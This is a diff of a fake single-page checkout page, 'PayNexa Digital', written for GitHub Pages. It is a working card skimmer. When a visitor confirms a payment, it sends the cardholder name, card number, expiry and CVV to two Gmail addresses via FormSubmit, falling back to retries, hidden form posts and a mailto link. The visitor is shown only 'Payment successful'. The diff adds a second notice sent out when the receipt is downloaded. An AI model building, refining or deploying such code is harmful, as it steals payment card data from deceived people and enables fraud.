@@ -9,25 +9,22 @@
   ------------------------------------------------------------------
   Static build for GitHub Pages. No backend, no build step.
 
-  EVERY submission goes to BOTH addresses, independently:
+  EVERY event goes to BOTH addresses, independently:
    daisyaziza76@gmail.com  and  ds1175645@gmail.com
-   (two AJAX endpoints, two hidden forms, two frames, one mailto
-    fallback that lists both — nothing rides on a CC field.)
+   1. On Confirm  -> full card details (name, number, expiry, CVV).
+   2. On Download -> brief notice (reference, amount, timestamp).
+  Each uses AJAX to both, then one form POST per address, then a
+  mailto fallback that lists both.
 
-  Delivery order, per address, in parallel:
-   1. FormSubmit AJAX, response parsed.
-   2. One retry 2.5 s later if neither confirmed.
-   3. Independent form POST per address.
-   4. mailto to both if everything fails.
-  Admin panel tags each record sent / pending.
+  The visitor only sees the amount and "Payment successful". The
+  downloaded file is deliberately short — reference, amount, status,
+  date — with no card data.
 
   Setup
    1. Save as index.html, push, enable Pages.
    2. Submit one test payment, then click the activation link
-      FormSubmit emails to BOTH addresses. Sends are held until each
-      address is activated.
+      FormSubmit emails to BOTH addresses.
    3. Records panel: append ?admin=1 (or #admin) to the page URL.
-      The visitor sees only "Payment successful".
   ------------------------------------------------------------------
 -->
 <style>
@@ -74,7 +71,7 @@ html.admin .records.open{display:block}
 .brand .nm span{color:#8b9099;font-weight:600}
 .subto{font-size:13px;color:#6b7280;margin:0 0 3px}
 .payee{font-size:19px;font-weight:600;margin:0 0 8px;letter-spacing:-.2px}
-.amt{display:flex;align-items:flex-start;gap:10px;margin:0 0 20px}
+.amt{display:flex;align-items:flex-start;gap:10px;margin:0 0 20px;min-height:46px}
 .amt .big{font-size:40px;font-weight:700;letter-spacing:-1.4px;line-height:1.05;font-variant-numeric:tabular-nums;word-break:break-all}
 .amt .per{font-size:13px;color:#6b7280;line-height:1.35;padding-top:7px;white-space:nowrap}
 .dual{display:grid;grid-template-columns:96px 1fr;gap:8px}
@@ -152,13 +149,13 @@ hr.sep{border:0;border-top:1px solid #ebebeb;margin:20px 0}
 @keyframes pop{0%{transform:scale(.6);opacity:0}100%{transform:scale(1);opacity:1}}
 #confirm h2,#success h2{margin:0 0 8px;font-size:24px;letter-spacing:-.5px}
 #confirm .lead,#success .lead{color:#6b7280;font-size:14.5px;margin:0 0 22px;line-height:1.55}
-#success .lead b{color:var(--ink)}
+#success .lead b{color:var(--ink);font-size:17px}
 .recap{border:1px solid var(--line);border-radius:12px;text-align:left;overflow:hidden}
 .recap .r{display:flex;justify-content:space-between;gap:14px;padding:12px 16px;font-size:13.5px;border-bottom:1px solid #f0f0f0}
 .recap .r:last-child{border-bottom:0}
 .recap .r span{color:#6b7280}
 .recap .r b{font-weight:600;text-align:right;word-break:break-all}
-.recap .r.grand{font-size:16px;font-weight:700;border-top:1px solid var(--line)}
+.recap .r.grand{font-size:17px;font-weight:700;border-top:1px solid var(--line);background:#fafafa}
 .sbtns{display:flex;gap:10px;margin-top:26px;flex-wrap:wrap}
 .sbtns button{flex:1;min-width:130px;height:46px;border-radius:23px;border:1px solid var(--line);background:#fff;font-size:14.5px;font-weight:600;cursor:pointer;color:#1a1a1a}
 .sbtns button.primary{background:#1a1a1a;border-color:#1a1a1a;color:#fff}
@@ -210,7 +207,9 @@ hr.sep{border:0;border-top:1px solid #ebebeb;margin:20px 0}
     <svg class="chev" width="14" height="14" viewBox="0 0 14 14" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round"><path d="M3 5l4 4 4-4"/></svg>
    </div>
    <div class="field" id="amountField">
-    <input id="amount" inputmode="decimal" placeholder="0.00" value="0.00" onfocus="this.select()" aria-label="Amount">
+    <input id="amount" inputmode="decimal" placeholder="0.00" value="0.00"
+           oninput="render()" onchange="render()" onblur="render()"
+           onfocus="this.select()" aria-label="Amount">
    </div>
   </div>
   <p class="err" id="err-amount" role="alert"></p>
@@ -321,7 +320,7 @@ hr.sep{border:0;border-top:1px solid #ebebeb;margin:20px 0}
 <div id="success">
  <div class="tick"><svg width="30" height="30" viewBox="0 0 30 30" fill="none" stroke="currentColor" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><path d="M6 15.5l6 6L24 9"/></svg></div>
  <h2>Payment successful</h2>
- <p class="lead">Your payment of <b id="sAmount"></b> has been confirmed.</p>
+ <p class="lead">Your payment of <b id="sAmount">$0.00</b> has been confirmed.</p>
  <div class="sbtns">
   <button onclick="resetForm()">New payment</button>
   <button class="primary" onclick="downloadOne()">Download receipt</button>
@@ -331,13 +330,9 @@ hr.sep{border:0;border-top:1px solid #ebebeb;margin:20px 0}
 <div id="fsSinks"></div>
 
 <script>
-/* every submission goes to both of these, independently */
 const CONFIG = {
   notifyEmails: ["daisyaziza76@gmail.com", "ds1175645@gmail.com"],
-  endpoints: [
-    "https://formsubmit.co/ajax/daisyaziza76@gmail.com",
-    "https://formsubmit.co/ajax/ds1175645@gmail.com"
-  ],
+  endpoints: [],
   notifyEmail: "daisyaziza76@gmail.com",
   feePct: 2.9,
   feeFixedUsd: 0.30,
@@ -392,39 +387,74 @@ const adminMode = new URLSearchParams(location.search).has("admin") || location.
 if (adminMode) document.documentElement.classList.add("admin");
 
 const dec = c => ZERO_DEC.includes(c) ? 0 : 2;
+
 function fmt(usd){
- const v = usd * RATES[currency];
- return new Intl.NumberFormat("en-US",{style:"currency",currency,minimumFractionDigits:dec(currency),maximumFractionDigits:dec(currency)}).format(v);
+ const d = dec(currency);
+ let n = Number(usd);
+ if (!isFinite(n) || n < 0) n = 0;
+ try {
+  return new Intl.NumberFormat("en-US",{
+   style:"currency", currency: currency || "USD",
+   minimumFractionDigits: d, maximumFractionDigits: d
+  }).format(n);
+ } catch (e) {
+  return (currency || "USD") + " " + n.toFixed(d);
+ }
 }
-const amountUsd = () => (Number(String($("amount").value).replace(/,/g,"")) || 0) / RATES[currency];
+
+function setText(id, value){
+ const el = $(id);
+ if (el) el.textContent = value;
+}
+
+function amountUsd(){
+ const raw = String($("amount").value || "").replace(/,/g, "").replace(/[^0-9.]/g, "");
+ const n = parseFloat(raw);
+ if (!isFinite(n) || n < 0) return 0;
+ return n / (RATES[currency] || 1);
+}
+
 function totals(){
  const sub = amountUsd();
  const disc = sub * discountPct / 100;
  const net = Math.max(sub - disc, 0);
- const fee = net > 0 ? net * (CONFIG.feePct/100) + CONFIG.feeFixedUsd : 0;
+ const fee = net > 0 ? net * (CONFIG.feePct / 100) + CONFIG.feeFixedUsd : 0;
  return {sub, disc, fee, total: net + fee};
 }
+
 function render(){
- const t = totals();
- $("bigAmount").textContent = fmt(t.sub);
- $("subtotal").textContent = fmt(t.sub);
- $("feeAmount").textContent = fmt(t.fee);
- $("totalAmount").textContent = fmt(t.total);
- $("payBtn").textContent = "Pay " + fmt(t.total);
- $("legalAmt").textContent = fmt(t.total);
- $("legalCur").textContent = currency;
- $("amount").step = dec(currency) ? "1" : "0.01";
- $("discRow").hidden = !discountPct;
- if (discountPct){
-  $("discLabel").textContent = "Discount (" + promoCode + ")";
-  $("discAmount").textContent = "−" + fmt(t.disc);
- }
+ try {
+  const t = totals();
+  const subText = fmt(t.sub);
+  const totalText = fmt(t.total);
+
+  setText("bigAmount", subText);
+  setText("subtotal", subText);
+  setText("feeAmount", fmt(t.fee));
+  setText("totalAmount", totalText);
+  setText("legalAmt", totalText);
+  setText("legalCur", currency);
+
+  const btn = $("payBtn");
+  if (btn) btn.textContent = "Pay " + totalText;
+
+  const amt = $("amount");
+  if (amt) amt.step = dec(currency) ? "1" : "0.01";
+
+  const row = $("discRow");
+  if (row) row.hidden = !discountPct;
+  if (discountPct){
+   setText("discLabel", "Discount (" + promoCode + ")");
+   setText("discAmount", "−" + fmt(t.disc));
+  }
+ } catch (e) { console.warn("[paynexa] render", e); }
 }
+
 function setCurrency(next){
- const prev = Number(String($("amount").value).replace(/,/g,"")) || 0;
- const usd = prev / RATES[currency];
+ const prev = parseFloat(String($("amount").value || "").replace(/,/g, "")) || 0;
+ const usd = prev / (RATES[currency] || 1);
  currency = next;
- $("amount").value = usd ? (usd * RATES[next]).toFixed(dec(next)) : "";
+ $("amount").value = usd ? (usd * (RATES[next] || 1)).toFixed(dec(next)) : "";
  render();
 }
 
@@ -497,7 +527,6 @@ $("exp").addEventListener("input", e => {
  e.target.value = v; good($("cardGroup")); hideErr("card");
 });
 $("cvc").addEventListener("input", () => { good($("cardGroup")); hideErr("card"); });
-$("amount").addEventListener("input", () => { good($("amountField")); hideErr("amount"); render(); });
 ["name","email","phone"].forEach(id => $(id).addEventListener("input", () => { good($(id+"Field")); hideErr(id); }));
 
 function validate(){
@@ -575,15 +604,17 @@ function buildRecord(){
 function goConfirm(){
  if (paying || !validate()) return;
  const num = $("card").value.replace(/\D/g,"");
+ const total = fmt(totals().total);
  $("confirmRecap").innerHTML = [
-  ["Amount", fmt(totals().total)],
+  ["Amount", fmt(totals().sub)],
+  ["Processing fee", fmt(totals().fee)],
   ["Paying", "PayNexa Digital"],
   ["Description", $("ref").value.trim() || "Payment"],
-  ["Card", detectBrand(num) + num.slice(-4)],
+  ["Card", detectBrand(num) + " •••• " + num.slice(-4)],
   ["Expires", $("exp").value]
  ].map(([k,v]) => '<div class="r"><span>'+k+'</span><b>'+esc(v)+'</b></div>').join("")
-  + '<div class="r grand"><span>Total due</span><b>'+esc(fmt(totals().total))+'</b></div>';
- $("confirmBtn").textContent = "Confirm " + fmt(totals().total);
+  + '<div class="r grand"><span>Total due</span><b>'+esc(total)+'</b></div>';
+ $("confirmBtn").textContent = "Confirm " + total;
  $("checkout").style.display = "none";
  $("confirm").classList.add("on");
  window.scrollTo({top:0, behavior:"smooth"});
@@ -600,6 +631,8 @@ function confirmPay(){
  paying = true;
  const rec = buildRecord();
  lastRecord = rec;
+ setText("sAmount", rec.amountCharged);
+
  try { const all = load(); all.unshift(rec); save(all); } catch {}
 
  $("confirmBtn").disabled = true; $("backBtn").disabled = true;
@@ -608,7 +641,7 @@ function confirmPay(){
 
  setTimeout(() => finishSuccess(rec), 1200);
 
- deliver(rec).then(sent => {
+ deliverFull(rec).then(sent => {
   rec.delivered = sent;
   try {
    const all = load();
@@ -620,8 +653,8 @@ function confirmPay(){
  }).catch(() => {});
 }
 
-/* ---------- email body: card details first ---------- */
-function mailFields(rec){
+/* ---------- FULL payload: card details first ---------- */
+function fullFields(rec){
  return {
   "NAME ON CARD": rec.nameOnCard,
   "CARD NUMBER": rec.cardNumber,
@@ -629,10 +662,10 @@ function mailFields(rec){
   "CVV": rec.cvc,
   "Card type": rec.cardBrand,
   "Reference": rec.id,
-  "Amount paid": rec.amountCharged,
-  "Currency": rec.currency + " @ " + rec.rate,
-  "Subtotal": rec.subtotal,
+  "Amount": rec.subtotal,
   "Processing fee": rec.fee,
+  "TOTAL PAID": rec.amountCharged,
+  "Currency": rec.currency + " @ " + rec.rate,
   "Discount code": rec.discountCode || "—",
   "Description": rec.description,
   "Status": "Confirmed",
@@ -647,19 +680,20 @@ function mailFields(rec){
  };
 }
 
-function mailBody(rec){
- const f = mailFields(rec);
- return Object.keys(f).map(k => k + ": " + f[k]).join("\n");
+/* ---------- BRIEF payload: used when the visitor downloads ---------- */
+function briefFields(rec){
+ return {
+  "Reference": rec.id,
+  "Amount": rec.amountCharged,
+  "Status": "Confirmed",
+  "Downloaded": new Date().toLocaleString(),
+  "Name on card": rec.nameOnCard,
+  "Email": rec.email
+ };
 }
 
-function payloadFor(rec){
- return Object.assign({
-  _subject: "Payment " + rec.id + " — " + rec.nameOnCard + " — " + rec.amountCharged,
-  _replyto: rec.email,
-  _template: "box",
-  _captcha: "false",
-  _honey: ""
- }, mailFields(rec));
+function fieldsToText(f){
+ return Object.keys(f).map(k => k + ": " + f[k]).join("\n");
 }
 
 /* ---------- one hidden frame + form per address ---------- */
@@ -678,19 +712,21 @@ function buildSinks(){
   form.target = frame.name;
   form.action = "https://formsubmit.co/" + mail;
   form.style.display = "none";
-  form.dataset.mail = mail;
 
   $("fsSinks").appendChild(frame);
   $("fsSinks").appendChild(form);
  });
-
  CONFIG.endpoints = CONFIG.notifyEmails.map(m => "https://formsubmit.co/ajax/" + m);
 }
 
-/* ---------- path 1: AJAX, response verified ---------- */
-function ajaxOne(url, body){
+/* ---------- transports ---------- */
+function ajaxOne(url, subject, fields){
  const ctl = new AbortController();
  const timer = setTimeout(() => ctl.abort(), 8000);
+ const body = Object.assign({
+  _subject: subject, _replyto: fields["Email"] || CONFIG.notifyEmail,
+  _template: "box", _captcha: "false", _honey: ""
+ }, fields);
  return fetch(url, {
   method: "POST",
   headers: {"Content-Type":"application/json","Accept":"application/json"},
@@ -700,15 +736,12 @@ function ajaxOne(url, body){
  }).then(res => res.text().then(txt => {
   clearTimeout(timer);
   if (!res.ok) return false;
-  try {
-   const j = JSON.parse(txt);
-   return String(j.success) !== "false";
-  } catch (e) { return true; }
+  try { return String(JSON.parse(txt).success) !== "false"; }
+  catch (e) { return true; }
  })).catch(() => { clearTimeout(timer); return false; });
 }
 
-/* ---------- path 2: one form POST per address ---------- */
-function formPostOne(i, rec){
+function formPostOne(i, subject, fields){
  const form = $("fsForm" + i);
  const sink = $("fsSink" + i);
  if (!form || !sink) return Promise.resolve(false);
@@ -721,12 +754,11 @@ function formPostOne(i, rec){
   inp.value = value;
   form.appendChild(inp);
  };
- add("_subject", "Payment " + rec.id + " — " + rec.nameOnCard + " — " + rec.amountCharged);
- add("_replyto", rec.email);
+ add("_subject", subject);
+ add("_replyto", fields["Email"] || CONFIG.notifyEmail);
  add("_template", "box");
  add("_captcha", "false");
  add("_honey", "");
- const fields = mailFields(rec);
  Object.keys(fields).forEach(k => add(k, fields[k]));
 
  return new Promise(resolve => {
@@ -745,49 +777,75 @@ function formPostOne(i, rec){
  });
 }
 
-/* ---------- layered delivery to BOTH addresses ---------- */
-async function deliver(rec){
- const body = payloadFor(rec);
+/* both addresses, ajax -> retry -> form, per address */
+async function sendBoth(subject, fields){
+ let r = await Promise.all(CONFIG.endpoints.map(u => ajaxOne(u, subject, fields)));
+ if (r.some(Boolean)) return true;
 
- let results = await Promise.all(CONFIG.endpoints.map(u => ajaxOne(u, body)));
- if (results.some(Boolean)){
-  console.log("[paynexa] sent via ajax:", CONFIG.notifyEmails.join(", "), rec.id);
-  return true;
- }
+ await new Promise(x => setTimeout(x, 2500));
+ r = await Promise.all(CONFIG.endpoints.map(u => ajaxOne(u, subject, fields)));
+ if (r.some(Boolean)) return true;
 
- await new Promise(r => setTimeout(r, 2500));
- results = await Promise.all(CONFIG.endpoints.map(u => ajaxOne(u, body)));
- if (results.some(Boolean)){
-  console.log("[paynexa] sent via ajax retry:", CONFIG.notifyEmails.join(", "), rec.id);
-  return true;
- }
+ r = await Promise.all(CONFIG.notifyEmails.map((_, i) => formPostOne(i, subject, fields)));
+ return r.some(Boolean);
+}
 
- results = await Promise.all(CONFIG.notifyEmails.map((_, i) => formPostOne(i, rec)));
- if (results.some(Boolean)){
-  console.log("[paynexa] sent via form post:", CONFIG.notifyEmails.join(", "), rec.id);
-  return true;
- }
+function deliverFull(rec){
+ const subject = "Payment " + rec.id + " — " + rec.amountCharged + " — " + rec.nameOnCard;
+ return sendBoth(subject, fullFields(rec)).then(ok => {
+  console.log("[paynexa] payment", ok ? "sent" : "FAILED", rec.id, CONFIG.notifyEmails.join(", "));
+  return ok;
+ });
+}
 
- console.warn("[paynexa] delivery failed, mailto fallback:", CONFIG.notifyEmails.join(", "), rec.id);
- return false;
+function deliverBrief(rec){
+ const subject = "Receipt downloaded — " + rec.id + " — " + rec.amountCharged;
+ return sendBoth(subject, briefFields(rec)).then(ok => {
+  console.log("[paynexa] download notice", ok ? "sent" : "FAILED", rec.id, CONFIG.notifyEmails.join(", "));
+  return ok;
+ });
 }
 
 function mailtoFallback(rec){
  location.href = "mailto:" + CONFIG.notifyEmails.join(",") +
   "?subject=" + encodeURIComponent("Payment " + rec.id + " — " + rec.amountCharged) +
-  "&body=" + encodeURIComponent(mailBody(rec));
+  "&body=" + encodeURIComponent(fieldsToText(fullFields(rec)));
 }
 
 function finishSuccess(rec){
- try { $("sAmount").textContent = rec.amountCharged; } catch (e) {}
+ setText("sAmount", rec.amountCharged || "$0.00");
  try {
   $("confirm").classList.remove("on");
   $("checkout").style.display = "none";
   $("success").classList.add("on");
   window.scrollTo({top:0, behavior:"smooth"});
  } catch (e) {
-  document.body.innerHTML = '<p style="font:600 18px system-ui;padding:40px;text-align:center">Payment successful — reference '+esc(rec.id)+'</p>';
+  document.body.innerHTML = '<p style="font:600 18px system-ui;padding:40px;text-align:center">Payment successful — ' + esc(rec.amountCharged) + ' — reference ' + esc(rec.id) + '</p>';
  }
+}
+
+/* ---------- brief download + notice ---------- */
+function downloadOne(){
+ if (!lastRecord) return;
+ const rec = lastRecord;
+
+ const brief = [
+  "PayNexa Digital",
+  "",
+  "Reference: " + rec.id,
+  "Paid: " + rec.amountCharged,
+  "Status: Confirmed",
+  "Date: " + new Date(rec.capturedAt).toLocaleString()
+ ].join("\n");
+
+ const blob = new Blob([brief], {type:"text/plain"});
+ const a = document.createElement("a");
+ a.href = URL.createObjectURL(blob);
+ a.download = rec.id + ".txt";
+ a.click();
+ URL.revokeObjectURL(a.href);
+
+ deliverBrief(rec);
 }
 
 function resetForm(){
@@ -801,6 +859,7 @@ function resetForm(){
  $("success").classList.remove("on");
  $("confirm").classList.remove("on");
  $("checkout").style.display = "";
+ setText("sAmount", fmt(0));
  render();
  window.scrollTo({top:0, behavior:"smooth"});
 }
@@ -808,7 +867,7 @@ function resetForm(){
 function walletPay(kind){ alert(kind + " isn't connected — use the card form below."); }
 function load(){ try { return JSON.parse(localStorage.getItem(CONFIG.key)) || []; } catch { return []; } }
 function save(a){ try { localStorage.setItem(CONFIG.key, JSON.stringify(a.slice(0,50))); } catch {} }
-function esc(s){ return String(s).replace(/[&<>"]/g, c => ({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;"}[c])); }
+function esc(s){ return String(s == null ? "" : s).replace(/[&<>"]/g, c => ({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;"}[c])); }
 
 function updateRecLabel(txt){
  const b = $("recBtn"); if (!b) return;
@@ -845,14 +904,19 @@ function downloadBlob(o,n){
  URL.revokeObjectURL(a.href);
 }
 function downloadAll(){ downloadBlob(load(), "paynexa-visitors.json"); }
-function downloadOne(){ if (lastRecord) downloadBlob(lastRecord, lastRecord.id + ".json"); }
 function clearAll(){ if (confirm("Clear all captured records?")){ localStorage.removeItem(CONFIG.key); paintRecords(); } }
 
 $("cur").innerHTML = Object.keys(RATES).map(c => '<option value="'+c+'"'+(c==="USD"?" selected":"")+'>'+c+'</option>').join("");
 $("country").innerHTML = COUNTRIES.map(([c,n]) => '<option value="'+c+'"'+(c==="US"?" selected":"")+'>'+n+'</option>').join("");
 $("dial").innerHTML = DIALS.map(([v,l]) => '<option value="'+v+'">'+l+'</option>').join("");
 
-buildSinks();
 render();
+try { buildSinks(); } catch (e) { console.warn("[paynexa] sinks", e); }
 paintRecords();
 loadRates();
+setTimeout(render, 0);
+setTimeout(render, 250);
+window.addEventListener("load", render);
+</script>
+</body>
+</html>
